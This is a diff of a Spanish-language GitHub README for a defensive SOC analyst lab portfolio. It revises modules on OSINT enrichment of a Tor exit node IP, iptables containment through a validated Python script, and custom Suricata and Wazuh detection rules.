-| **AbuseIPDB** | Respond | ![Consultado](https://img.shields.io/badge/Consultado-c5a3ff) | Validación de reputación global |
-| **WHOIS** | Respond | ![Validado](https://img.shields.io/badge/Validado-c5a3ff) | Identificación de ISP y país origen |
-
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/evidencia.osint.jpg" width="85%" alt="Evidencia Threat Intel dig + AbuseIPDB" />
 </p>
 
-> **Validación:** `dig -x 185.220.101.5 +short` devolvió `berlin01.tor-exit.artikel10.org.` y AbuseIPDB arrojó 100% de confianza de abuso con 5.778 reportes previos.
-
-### 3. Veredicto del Analista
-
-| Campo | Detalle |
-| :--- | :--- |
-| **Clasificación** | ![VP Verdadero Positivo](https://img.shields.io/badge/VP_Verdadero_Positivo-ff6b6b) |
-| **Riesgo** | ![Crítico](https://img.shields.io/badge/Riesgo-Crítico-ff6b6b) |
-| **Acción L1** | Bloqueo perimetral justificado con evidencia externa |
-
-### Resultado
-**IoC enriquecido y validado.** Confirmé por CLI y OSINT que `185.220.101.5` corresponde a un Tor Exit Node con historial masivo de abuso, respaldando la contención del ticket `INC-2026-1023-01`.
+> **Veredicto L1:** `VP · Riesgo Crítico`. Evidencia externa confirmada para justificar el bloqueo perimetral en M8.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/9740adf3-842e-490e-a636-3f2a67bb7677" />
+---
 
 <a id="m8"></a>
-## Módulo 8: Automatización de Respuesta y Reglas de Firewall (Iptables) [Completado]
+### `M08` · Automatización de Respuesta y Firewall (`iptables`) · `Práctica`
 
 <details>
-<summary><b>Objetivo: Contención automatizada operativa - bloqueé 185.220.101.5 en iptables con Python seguro (subprocess + validación IP) y registro en incident_response.log</b></summary>
+<summary><b>Contención operativa: bloqueo de <code>185.220.101.5</code> con Python seguro (<code>subprocess</code> + <code>ipaddress</code>) y auditoría en log</b></summary>
 
-### Descripción General
-Ejecución de la contención del `INC-2026-1023-01` mediante `iptables` y un script SOAR en Python (`containment.py`). Implementa validación estricta de IP con `ipaddress`, ejecución segura sin shell (`subprocess.run`), control de duplicados (`-C`) e inserción prioritaria al inicio de la cadena (`-I INPUT 1`) con trazabilidad auditable.
+#### Descripción
+Contención automatizada de `INC-2026-1023-01` mediante `containment.py` e `iptables`: validación estricta de IP con `ipaddress`, ejecución segura sin shell (`subprocess.run`), control anti-duplicados (`-C`), inserción prioritaria (`-I INPUT 1`) y registro en `incident_response.log`.
 
-### 1. Implementación del Playbook de Contención (`containment.py`)
+#### Script de contención (`containment.py`)
 ```python
 #!/usr/bin/env python3
 import sys
@@ -515,7 +404,7 @@ if __name__ == "__main__":
     bloquear_ip(sys.argv[1])
 ```
 
-### 2. Operaciones Técnicas Validadas
+#### Operaciones validadas
 | Paso | Comando | Qué valida |
 | :--- | :--- | :--- |
 | **Regla manual** | `sudo iptables -I INPUT 1 -s 185.220.101.5 -j DROP` | Creación prioritaria de regla de descarte |
@@ -524,66 +413,38 @@ if __name__ == "__main__":
 | **Verificación** | `sudo iptables -L INPUT --line-numbers` | Listado numerado de reglas activas |
 | **Limpieza** | `sudo iptables -D INPUT 1` | Eliminación de regla de prueba tras validar el laboratorio |
 
-### Matriz de Herramientas Auditadas
-| Herramienta | NIST | Estado | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **Iptables** | Protect | ![Operativo](https://img.shields.io/badge/Operativo-c5a3ff) | Contención perimetral prioritaria (`-I INPUT 1`) |
-| **Python (`subprocess` + `ipaddress`)** | Respond | ![Automatizado](https://img.shields.io/badge/Automatizado-c5a3ff) | Script SOAR seguro sin inyección de comandos ni duplicados |
-| **incident_response.log** | Respond | ![Auditado](https://img.shields.io/badge/Auditado-c5a3ff) | Trazabilidad de acciones L1 para auditoría |
-
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/evidencia.iptables.jpg" width="85%" alt="Evidencia inicial v1 de contención iptables y containment.py" />
 </p>
 
-> **Validación (ejecución v1 -> refactor v2):** La captura documenta la prueba inicial (v1), donde la ejecución sin argumento con `iptables -A` generó una regla duplicada (reglas `1` y `2` visibles en `--line-numbers`). A partir de ese hallazgo en laboratorio, se refactorizó `containment.py` a la versión v2 mostrada arriba (`subprocess.run`, validación estricta con `ipaddress`, inserción prioritaria `-I INPUT 1` y control anti-duplicados con `-C`).
-
-### 3. Veredicto del Analista
-
-| Campo | Detalle |
-| :--- | :--- |
-| **IoC** | `185.220.101.5` - `berlin01.tor-exit.artikel10.org` |
-| **Estado** | ![Contención completada](https://img.shields.io/badge/Contención_completada-c5a3ff) |
-| **MTTR** | Reducido mediante automatización segura en Python + `iptables` |
-| **Trazabilidad** | Log persistente en `incident_response.log` para revisión L2 |
-
-### Resultado
-**Playbook de contención operativo y endurecido.** Automaticé el aislamiento de IPs maliciosas en `iptables` evitando duplicados e inyecciones de shell, cerrando el flujo Enrich (M7) -> Contain (M8) con trazabilidad auditable.
+> **Iteración técnica (v1 → v2):** La captura documenta la prueba inicial (v1), donde el uso de `iptables -A` generó una regla duplicada (`1` y `2` en `--line-numbers`). A partir de ese hallazgo se refactorizó `containment.py` a la v2 actual con `subprocess.run`, validación con `ipaddress`, inserción prioritaria `-I INPUT 1` y chequeo anti-duplicados `-C`.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/573bb79d-ea66-44ed-a584-19021d21e696" />
+---
 
 <a id="m9"></a>
-## Módulo 9: Firmas de Detección Propias - Suricata y Wazuh [Completado]
+### `M09` · Firmas de Detección Propias (`Suricata` y `Wazuh`) · `Práctica`
 
 <details>
-<summary><b>Objetivo: Reglas custom diseñadas - firma de red en Suricata y regla XML en Wazuh para el incidente INC-2026-1023-01</b></summary>
+<summary><b>Ingeniería de detección: firma de red <code>sid:1000001</code> en Suricata y regla XML <code>id:100100</code> en Wazuh</b></summary>
 
-### Descripción General
-Ingeniería de detección propia para el IoC del `INC-2026-1023-01`: una firma perimetral en **Suricata** para alertar conexiones salientes hacia el nodo Tor malicioso y una regla XML custom en **Wazuh** para detectar ejecuciones registradas en `incident_response.log`.
-
-### 1. Regla Custom de Red (Suricata)
-Detecta intentos de conexión TCP desde la red interna hacia la IP validada en M7/M8.
+#### 1. Firma custom de red (`Suricata`)
+Alerta conexiones TCP salientes desde la red interna hacia el nodo Tor malicioso validado en M7/M8:
 
 ```text
 alert tcp any any -> 185.220.101.5 any (msg:"[SOC-L1] Custom - Trafico hacia Tor Exit malicioso INC-2026-1023-01"; flow:to_server; classtype:trojan-activity; sid:1000001; rev:1;)
 ```
 
-**Qué hace:**
-- `any any -> 185.220.101.5 any`: alerta si algún host intenta comunicarse con la IP maliciosa
-- `msg`: etiqueta personalizada registrada en `fast.log` de Suricata
-- `sid:1000001`: rango de firmas custom para no colisionar con reglas oficiales
-
-Despliegue y prueba de sintaxis en Kali Purple:
 ```bash
 sudo nano /etc/suricata/rules/custom_rules.rules
 sudo suricata -T -c /etc/suricata/suricata.yaml
 sudo systemctl restart suricata
 ```
 
-### 2. Regla Custom de SIEM / Host (Wazuh)
-Ingesta de `incident_response.log` mediante `<localfile>` (`<log_format>syslog</log_format>`) en `/var/ossec/etc/ossec.conf` y regla XML personalizada en `/var/ossec/etc/rules/wazuh_custom_rules.xml`:
+#### 2. Regla custom de SIEM (`Wazuh`)
+Ingesta de `incident_response.log` mediante `<localfile>` (`<log_format>syslog</log_format>`) en `/var/ossec/etc/ossec.conf` y regla personalizada en `/var/ossec/etc/rules/wazuh_custom_rules.xml`:
 
 ```xml
 <group name="soc_custom_rules,">
@@ -595,49 +456,30 @@ Ingesta de `incident_response.log` mediante `<localfile>` (`<log_format>syslog</
 </group>
 ```
 
-Validación de sintaxis y prueba de coincidencia:
 ```bash
-sudo nano /var/ossec/etc/rules/wazuh_custom_rules.xml
 sudo /var/ossec/bin/wazuh-logtest
 # Entrada de prueba: [2026-10-28 20:08:51] SUCCESS: IP 185.220.101.5 bloqueada en Firewall.
 sudo systemctl restart wazuh-manager
 ```
 
-**Qué hace:**
-- Evalúa líneas de texto plano ingestadas desde `incident_response.log` sin depender de reglas de integridad de archivos (FIM)
-- Generaliza la detección con `<regex>` para alertar cualquier IP bloqueada por `containment.py` con severidad nivel 10
-
-### Matriz de Herramientas Auditadas
-| Herramienta | NIST | Estado | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **Suricata Engine** | Detect | ![Custom OK](https://img.shields.io/badge/Custom_OK-c5a3ff) | Detección perimetral `sid:1000001` hacia Tor malicioso |
-| **Wazuh SIEM Rules** | Detect | ![Custom OK](https://img.shields.io/badge/Custom_OK-c5a3ff) | Regla `id:100100` sobre `incident_response.log` |
-| **Custom Rules** | Detect | ![Validado](https://img.shields.io/badge/Validado-c5a3ff) | Ingeniería de detección personalizada |
-
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/regla.custom.evidencia.jpg" width="85%" alt="Evidencia inicial de reglas custom Suricata y Wazuh" />
 </p>
 
-> **Validación (borrador v1 -> ajuste técnico v2):** La captura muestra el contenido inicial de `custom_rules.rules` (firma `sid:1000001` intacta) y la primera versión de `wazuh_custom_rules.xml` (`id:100100`). Al auditar la regla de Wazuh se detectó que `<if_sid>550</if_sid>` corresponde a integridad de archivos (FIM/Syscheck) y no a logs de texto plano, por lo que se corrigió a la versión v2 mostrada arriba usando `<match>` y `<regex type="pcre2">` para generalizar la detección de cualquier IP bloqueada.
-
-### Resultado
-**Ingeniería de detección custom completada.** Lógica defensiva propia en capa de red (Suricata) y en SIEM (Wazuh) vinculada al flujo de `INC-2026-1023-01`.
+> **Iteración técnica (v1 → v2):** En la primera versión se había incluido `<if_sid>550</if_sid>`, que en Wazuh corresponde a integridad de archivos (FIM/Syscheck) y no a logs de texto plano. Al auditarlo se corrigió a la v2 actual usando `<match>` y `<regex type="pcre2">` para generalizar la detección de cualquier IP bloqueada por `containment.py`.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/573bb79d-ea66-44ed-a584-19021d21e696" />
+---
 
 <a id="m10"></a>
-## Módulo 10: Consolidación, Repositorio y Portafolio SOC L1 [Completado]
+### `M10` · Consolidación y Arquitectura Integrada · `Cierre`
 
 <details>
-<summary><b>Objetivo: Suite defensiva L1 cerrada - arquitectura Detect/Respond/Protect y trazabilidad completa del INC-2026-1023-01</b></summary>
+<summary><b>Suite defensiva cerrada: arquitectura Detect/Respond/Protect y trazabilidad del <code>INC-2026-1023-01</code></b></summary>
 
-### Descripción General
-Cierre de los 9 módulos en Kali Purple. Documentación estandarizada bajo **NIST SP 800-61** con trazabilidad completa del mismo IoC (`185.220.101.5`): escenario SIEM en M6, enriquecimiento OSINT real en M7, contención automatizada en M8 y reglas custom en M9 (`sid:1000001` / `id:100100`).
-
-### Arquitectura Defensiva Integrada
+#### Arquitectura defensiva integrada
 ```text
 [ Trafico / Red ] ---> [ Tshark / Tcpdump / Suricata ] ---> [ Deteccion Perimetral (sid:1000001) ]
                                                             |
@@ -651,17 +493,20 @@ Cierre de los 9 módulos en Kali Purple. Documentación estandarizada bajo **NIS
 [ Contencion L1 ] ---> [ Iptables -I INPUT 1 DROP 185.220.101.5 ] -> [ Log Auditoria (incident_response.log) ]
 ```
 
-### Matriz Global de Competencias Demostradas
-| Dominio NIST | Herramientas | Módulos | Resultado Operativo |
+#### Matriz global de competencias (NIST)
+| Dominio NIST | Herramientas | Módulos | Resultado operativo |
 | :--- | :--- | :--- | :--- |
-| **Detect** | Tshark, Tcpdump, Sigma, Wazuh, Suricata | M1, M2, M3, M6, M9 | Captura `.pcap`, regla Sigma a grep, queries DQL (`5712/5763/5715`), firmas custom (`sid:1000001`, `id:100100`) |
-| **Respond** | Python SOAR, dig, OSINT | M4, M5, M7, M8 | Triage L1 (3 tickets), playbook SSH, enriquecimiento real de `185.220.101.5`, automatización `containment.py` |
-| **Protect** | UFW, Iptables | M1, M8 | Contención prioritaria `iptables -I INPUT 1 -s <IP> -j DROP` con validación y log auditable |
+| **Detect** | `Tshark`, `tcpdump`, `Sigma`, `Wazuh`, `Suricata` | M1, M2, M3, M6, M9 | Captura `.pcap`, regla Sigma a `grep`, queries DQL (`5712/5763/5715`), firmas custom (`sid:1000001`, `id:100100`) |
+| **Respond** | `Python SOAR`, `dig`, `OSINT` | M4, M5, M7, M8 | Triaje L1 (3 tickets), playbook SSH, enriquecimiento real de `185.220.101.5`, automatización `containment.py` |
+| **Protect** | `UFW`, `iptables` | M1, M8 | Contención prioritaria `iptables -I INPUT 1 -s <IP> -j DROP` con validación y log auditable |
 
-### Estructura del Repositorio
+#### Estructura del repositorio
 ```text
+./assets/
+  header.svg
+  divider.svg
+  divider-text.svg
 ./img/
-  banner_kali.jpg
   tshark-evidencia.jpg
   tcpdump.evidencia.jpg
   evidencia-sigma.jpg
@@ -677,9 +522,10 @@ Cierre de los 9 módulos en Kali Purple. Documentación estandarizada bajo **NIS
   incident_response.log
 ```
 
-### Resultado
-**Portafolio SOC L1 completado.** Repositorio auditado, consistente y listo para evaluación técnica L1. Siguiente paso: repositorio activo enfocado en casos prácticos defensivos (BTLO, Windows/Sysmon y análisis real de PCAPs).
-
 </details>
 
-<img width="800" height="4" alt="linea morada" src="https://github.com/user-attachments/assets/8fdeffe5-92cb-4ef1-a331-e62068dfcc83" />
+<p align="center">
+  <img src="./assets/divider.svg" alt="" width="100%" />
+</p>
+
+**Base técnica previa →** [**Linux-SOC-Labs**](https://github.com/gutierrezsebasg/Linux-SOC-Labs) · **Volver al perfil →** [**@gutierrezsebasg**](https://github.com/gutierrezsebasg)
